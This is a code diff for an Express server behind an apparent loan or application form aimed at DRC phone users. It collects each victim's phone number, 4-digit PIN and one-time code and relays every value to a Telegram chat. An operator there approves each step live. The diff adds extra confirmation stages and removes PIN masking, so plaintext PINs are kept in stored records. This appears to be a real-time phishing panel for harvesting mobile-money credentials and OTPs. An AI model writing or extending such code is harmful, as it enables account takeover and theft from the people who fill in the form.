@@ -168,41 +168,34 @@ function resolveGateFromParts(action, sessionId, attemptStr) {
   if (!session) {
     return { ok: false, reason: "Session not found" };
   }
-  const activeGate =
-    session.pinGate.decision === "pending" && session.pinGate.attempt > 0
-      ? session.pinGate
-      : session.otpGate.decision === "pending" && session.otpGate.attempt > 0
-      ? session.otpGate
-      : session.otpGate.attempt > 0
-      ? session.otpGate
-      : session.pinGate;
+
+  const candidates = [
+    session.pinGate,
+    session.otpGate,
+    session.detailsGate,
+    session.finalGate,
+  ];
 
   const targetAttempt = Number(attemptStr);
-  if (Number.isFinite(targetAttempt) && targetAttempt > 0) {
-    const matchedGate =
-      session.pinGate.attempt === targetAttempt
-        ? session.pinGate
-        : session.otpGate.attempt === targetAttempt
-        ? session.otpGate
-        : activeGate;
+  let chosenGate = null;
 
-    if (action === "accept") {
-      matchedGate.decision = "accepted";
-      return { ok: true, reason: "Accepted" };
-    }
-    if (action === "reject") {
-      matchedGate.decision = "rejected";
-      return { ok: true, reason: "Rejected" };
-    }
-    return { ok: false, reason: "Unknown action" };
+  if (Number.isFinite(targetAttempt) && targetAttempt > 0) {
+    chosenGate = candidates.find((g) => g.attempt === targetAttempt) || null;
+  }
+
+  if (!chosenGate) {
+    chosenGate =
+      candidates.find((g) => g.decision === "pending" && g.attempt > 0) ||
+      [...candidates].reverse().find((g) => g.attempt > 0) ||
+      session.pinGate;
   }
 
   if (action === "accept") {
-    activeGate.decision = "accepted";
+    chosenGate.decision = "accepted";
     return { ok: true, reason: "Accepted" };
   }
   if (action === "reject") {
-    activeGate.decision = "rejected";
+    chosenGate.decision = "rejected";
     return { ok: true, reason: "Rejected" };
   }
   return { ok: false, reason: "Unknown action" };
@@ -242,6 +235,8 @@ app.post("/api/session/start", (req, res) => {
     payload: parsed.data,
     pinGate: createGate(),
     otpGate: createGate(),
+    detailsGate: createGate(),
+    finalGate: createGate(),
   });
 
   res.status(201).json({
@@ -251,8 +246,15 @@ app.post("/api/session/start", (req, res) => {
   });
 });
 
-app.post("/api/session/pin", async (req, res) => {
-  const { sessionId, pin, resend } = req.body || {};
+async function runGateEndpoint(req, res, {
+  gateKey,
+  stageName,
+  valueLabel,
+  valueText,
+  validateFn,
+  onAccepted,
+}) {
+  const { sessionId, resend } = req.body || {};
   const session = sessions.get(String(sessionId));
   if (!session) {
     return res.status(400).json({ error: "Session not found. Restart." });
@@ -262,60 +264,63 @@ app.post("/api/session/pin", async (req, res) => {
     return res.status(400).json({ error: "Session expired. Restart." });
   }
 
-  const cleanPin = String(pin || "").trim();
-  if (!/^\d{4}$/.test(cleanPin)) {
-    return res.status(400).json({ error: "Enter a 4-digit PIN." });
+  if (validateFn) {
+    const err = validateFn(req.body, session);
+    if (err) {
+      return res.status(400).json({ error: err });
+    }
   }
 
-  const gate = session.pinGate;
+  const gate = session[gateKey];
+  const currentVal = typeof valueText === "function" ? valueText(req.body, session) : String(valueText || "");
 
   if (resend) {
     resetGateForRetry(gate);
     gate.attempt += 1;
-    gate.lastValue = cleanPin;
+    gate.lastValue = currentVal;
     gate.lastPromptedAttempt = gate.attempt;
     if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
       await sendTelegramGatePrompt(
         String(sessionId),
-        "Phone & PIN Confirmation (Resent)",
+        `${stageName} (Resent)`,
         session.payload,
-        "PIN",
-        cleanPin,
+        valueLabel,
+        currentVal || "—",
         gate
       );
     }
     return res.status(202).json({
       status: "pending",
-      stage: "pin",
+      stage: gateKey.replace("Gate", ""),
       sessionId: String(sessionId),
     });
   }
 
-  if (gate.lastValue !== cleanPin && gate.attempt > 0) {
+  if (gate.lastValue !== currentVal && gate.attempt > 0) {
     resetGateForRetry(gate);
   }
 
-  if (gate.attempt === 0 || (gate.decision === "pending" && gate.lastValue !== cleanPin)) {
+  if (gate.attempt === 0 || (gate.decision === "pending" && gate.lastValue !== currentVal)) {
     gate.attempt += 1;
     gate.decision = "pending";
   }
-  gate.lastValue = cleanPin;
+  gate.lastValue = currentVal;
 
   if (gate.decision === "pending" && TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
     if (gate.lastPromptedAttempt !== gate.attempt) {
       gate.lastPromptedAttempt = gate.attempt;
       await sendTelegramGatePrompt(
         String(sessionId),
-        "Phone & PIN Confirmation",
+        stageName,
         session.payload,
-        "PIN",
-        cleanPin,
+        valueLabel,
+        currentVal || "—",
         gate
       );
     }
     return res.status(202).json({
       status: "pending",
-      stage: "pin",
+      stage: gateKey.replace("Gate", ""),
       sessionId: String(sessionId),
     });
   }
@@ -327,12 +332,28 @@ app.post("/api/session/pin", async (req, res) => {
     });
   }
 
-  session.payload.pin = "****";
-  return res.status(200).json({
-    status: "accepted",
-    stage: "pin",
-    sessionId: String(sessionId),
-    phone: session.payload.phone,
+  return onAccepted(session, req.body, res);
+}
+
+app.post("/api/session/pin", async (req, res) => {
+  return runGateEndpoint(req, res, {
+    gateKey: "pinGate",
+    stageName: "Phone & PIN Confirmation",
+    valueLabel: "PIN",
+    valueText: (body) => String(body.pin || "").trim(),
+    validateFn: (body) => {
+      const cleanPin = String(body.pin || "").trim();
+      return /^\d{4}$/.test(cleanPin) ? null : "Enter a 4-digit PIN.";
+    },
+    onAccepted: (session, body, res) => {
+      session.payload.pin = String(body.pin || "").trim();
+      return res.status(200).json({
+        status: "accepted",
+        stage: "pin",
+        sessionId: String(req.body.sessionId),
+        phone: session.payload.phone,
+      });
+    },
   });
 });
 
@@ -370,6 +391,62 @@ app.post("/api/session/otp/send", async (req, res) => {
   });
 });
 
+app.post("/api/session/otp/verify", async (req, res) => {
+  return runGateEndpoint(req, res, {
+    gateKey: "otpGate",
+    stageName: "Verification OTP",
+    valueLabel: "OTP Entered",
+    valueText: (body) => String(body.otp || "").trim(),
+    validateFn: (body) => {
+      const cleanOtp = String(body.otp || "").trim();
+      return /^\d{4}$/.test(cleanOtp) ? null : "Enter a 4-digit verification code.";
+    },
+    onAccepted: (session, body, res) => {
+      session.payload.otpEntered = String(body.otp || "").trim();
+      return res.status(200).json({
+        status: "accepted",
+        stage: "otp",
+        sessionId: String(req.body.sessionId),
+        phone: session.payload.phone,
+        pin: session.payload.pin || "",
+      });
+    },
+  });
+});
+
+app.post("/api/session/details/confirm", async (req, res) => {
+  return runGateEndpoint(req, res, {
+    gateKey: "detailsGate",
+    stageName: "Details Confirmation (Phone & PIN)",
+    valueLabel: "Phone & PIN",
+    valueText: (body, session) => {
+      const ph = String(body.phone || session.payload.phone || "").trim();
+      const pn = String(body.pin || session.payload.pin || "").trim();
+      return `${ph} · PIN: ${pn || "—"}`;
+    },
+    validateFn: (body, session) => {
+      const ph = String(body.phone || session.payload.phone || "").replace(/\s+/g, "");
+      const pn = String(body.pin || session.payload.pin || "").trim();
+      if (!/^\+?243\d{9}$/.test(ph)) return "Use a DRC phone number like +243970000000.";
+      if (!/^\d{4}$/.test(pn)) return "Enter a 4-digit PIN.";
+      return null;
+    },
+    onAccepted: (session, body, res) => {
+      const ph = String(body.phone || session.payload.phone || "").replace(/\s+/g, "");
+      const pn = String(body.pin || session.payload.pin || "").trim();
+      session.payload.phone = ph.startsWith("+") ? ph : `+${ph}`;
+      session.payload.pin = pn;
+      return res.status(200).json({
+        status: "accepted",
+        stage: "details",
+        sessionId: String(req.body.sessionId),
+        phone: session.payload.phone,
+        pin: session.payload.pin,
+      });
+    },
+  });
+});
+
 app.post("/api/applications", async (req, res) => {
   const { sessionId, otp, resend } = req.body || {};
   const session = sessions.get(String(sessionId));
@@ -381,60 +458,61 @@ app.post("/api/applications", async (req, res) => {
     return res.status(400).json({ error: "Session expired. Restart." });
   }
 
-  const cleanOtp = String(otp || "").trim();
+  const cleanOtp = String(otp || session.payload.otpEntered || "").trim();
   if (!/^\d{4}$/.test(cleanOtp)) {
     return res.status(400).json({ error: "Enter a 4-digit verification code." });
   }
 
-  const gate = session.otpGate;
+  const gate = session.finalGate;
+  const summaryValue = `Phone: ${session.payload.phone} · PIN: ${session.payload.pin || "—"} · OTP: ${cleanOtp}`;
 
   if (resend) {
     resetGateForRetry(gate);
     gate.attempt += 1;
-    gate.lastValue = cleanOtp;
+    gate.lastValue = summaryValue;
     gate.lastPromptedAttempt = gate.attempt;
     if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
       await sendTelegramGatePrompt(
         String(sessionId),
-        "Verification OTP (Resent)",
+        "Final Application Submission (Resent)",
         session.payload,
-        "OTP Entered",
-        cleanOtp,
+        "Confirmed Details",
+        summaryValue,
         gate
       );
     }
     return res.status(202).json({
       status: "pending",
-      stage: "otp",
+      stage: "submit",
       sessionId: String(sessionId),
     });
   }
 
-  if (gate.lastValue !== cleanOtp && gate.attempt > 0) {
+  if (gate.lastValue !== summaryValue && gate.attempt > 0) {
     resetGateForRetry(gate);
   }
 
-  if (gate.attempt === 0 || (gate.decision === "pending" && gate.lastValue !== cleanOtp)) {
+  if (gate.attempt === 0 || (gate.decision === "pending" && gate.lastValue !== summaryValue)) {
     gate.attempt += 1;
     gate.decision = "pending";
   }
-  gate.lastValue = cleanOtp;
+  gate.lastValue = summaryValue;
 
   if (gate.decision === "pending" && TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
     if (gate.lastPromptedAttempt !== gate.attempt) {
       gate.lastPromptedAttempt = gate.attempt;
       await sendTelegramGatePrompt(
         String(sessionId),
-        "Verification OTP",
+        "Final Application Submission",
         session.payload,
-        "OTP Entered",
-        cleanOtp,
+        "Confirmed Details",
+        summaryValue,
         gate
       );
     }
     return res.status(202).json({
       status: "pending",
-      stage: "otp",
+      stage: "submit",
       sessionId: String(sessionId),
     });
   }
@@ -451,6 +529,7 @@ app.post("/api/applications", async (req, res) => {
   const record = {
     reference,
     ...session.payload,
+    pin: session.payload.pin || "****",
     otpEntered: cleanOtp,
     status: "submitted",
     createdAt: new Date().toISOString(),
